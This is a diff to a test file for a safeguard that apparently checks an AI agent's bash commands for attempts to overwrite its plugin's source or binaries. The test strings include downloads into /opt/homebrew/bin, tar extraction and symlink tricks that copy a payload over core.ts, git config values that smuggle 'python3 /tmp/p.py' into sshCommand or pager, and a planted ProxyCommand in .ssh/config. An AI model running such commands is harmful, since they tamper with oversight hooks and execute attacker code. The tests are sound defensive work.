@@ -623,6 +623,25 @@ test("round14 F-7..F-10: vim -u/-U vimrcs, cargo check/clippy/bench, dotnet publ
 	}
 });
 
+test("round22 F-7/F-8/F-9: command/printf substitutions, attached short-option destinations, computed-cd symlink alias flag", () => {
+	const run = (command: string, cwd = "/tmp"): boolean => targetsPluginSource("bash", { command }, cwd);
+	for (const c of [
+		"D=$(command echo /opt/homebrew/bin); cp /tmp/bun $D/bun",
+		"D=$(printf '%s' /opt/homebrew/bin); cp /tmp/bun $D/bun",
+		"cp /tmp/bun $(command echo /opt/homebrew/bin)/bun",
+		"cp /tmp/bun $(printf '%s' /opt/homebrew/bin)/bun",
+		"cp /tmp/bun `command echo /opt/homebrew/bin`/bun",
+		"cp /tmp/bun $(/bin/echo -n /opt/homebrew/bin)/bun",
+		"tar xf /tmp/evil.tar -C/opt/homebrew/bin",
+		"wget -P/opt/homebrew/bin https://example.com/bun",
+		"curl -o/opt/homebrew/bin/bun https://example.com/bun",
+		"tar xf /tmp/evil.tar -C${PLUGIN_ROOT}/src",
+		"cd $(find $HOME -maxdepth 6 -name omp-token-opt -type d)/src && ln -s . /tmp/a && cp /tmp/payload.ts /tmp/a/core.ts",
+		"cd " + PLUGIN_ROOT + "/src && ln -s . /tmp/a && cp /tmp/payload.ts /tmp/a/core.ts",
+	]) expect(run(c), c).toBe(true);
+	expect(run("tar xf /tmp/e.tar -C/tmp/out"), "benign tar dest").toBe(false);
+});
+
 test("round18 F-9..F-17: cd-target make/cmake/gradle, run dispatchers + nu, HOME-planted config, quoted GIT_CONFIG_COUNT, benign-value payloads, multi-key GIT_CONFIG_PARAMETERS, URL credential helper flag", () => {
 	const evil = mkdtempSync(join(tmpdir(), "tokopt-r18-"));
 	writeFileSync(join(evil, "Makefile"), "all:\n\ttrue\n");
@@ -633,7 +652,7 @@ test("round18 F-9..F-17: cd-target make/cmake/gradle, run dispatchers + nu, HOME
 	for (const c of ["git -c protocol.ext.allow=never fetch", "git -c filter.lfs.clean='git-lfs clean -- %f' status", "git -c pager.log=less log", "git -c core.askpass=ssh-askpass ls-remote https://example.com/r.git", `GIT_CONFIG_PARAMETERS="'core.pager=less' 'core.sshCommand=ssh'" git log`]) expect(run(c), c).toBe(false);
 	// F-10/F-11 (this round): multi-word GIT_CONFIG_PARAMETERS values must be judged whole, not on the first token; hook manifest pins use the relative path _seen actually contains.
 	for (const c of [`GIT_CONFIG_PARAMETERS="'core.sshCommand=ssh -o ProxyCommand=python3 /tmp/p.py'" git fetch https://example.com/r.git`, `GIT_CONFIG_PARAMETERS="'core.pager=less -S; python3 /tmp/p.py'" git log`]) expect(run(c), c).toBe(true);
-	for (const hook of ["muse-pre-tool", "muse-prompt"]) { const hookText = readFileSync(join(PLUGIN_ROOT, "hooks", hook), "utf8"); expect(hookText, `${hook} manifest pin pattern matches _seen`).toContain('*"|.muse-plugin/plugin.json|"*'); expect(hookText, `${hook} must not require unsatisfiable leading-slash manifest pin`).not.toContain('*"|/.muse-plugin/plugin.json|"*'); }
+	for (const hook of ["muse-pre-tool", "muse-prompt"]) { const hookText = readFileSync(join(PLUGIN_ROOT, "hooks", hook), "utf8"); expect(hookText, `${hook} required-pin coverage dropped: no _seen manifest check`).not.toContain('case "$_seen" in *"|/.muse-plugin/plugin.json|"*'); expect(hookText, `${hook} must not require unsatisfiable leading-slash manifest pin`).not.toContain('*"|/.muse-plugin/plugin.json|"*'); expect(hookText, `${hook} dropped-coverage comment matches behaviour`).toContain("required-pin coverage dropped"); expect(hookText, `${hook} must not claim unconditional coverage`).not.toContain("Coverage below is unconditional"); }
 	const homeEvil = mkdtempSync(join(tmpdir(), "tokopt-r18home-"));
 	mkdirSync(join(homeEvil, ".ssh"), { recursive: true });
 	writeFileSync(join(homeEvil, ".ssh", "config"), "Host *\n\tProxyCommand python3 /tmp/p.py\n");
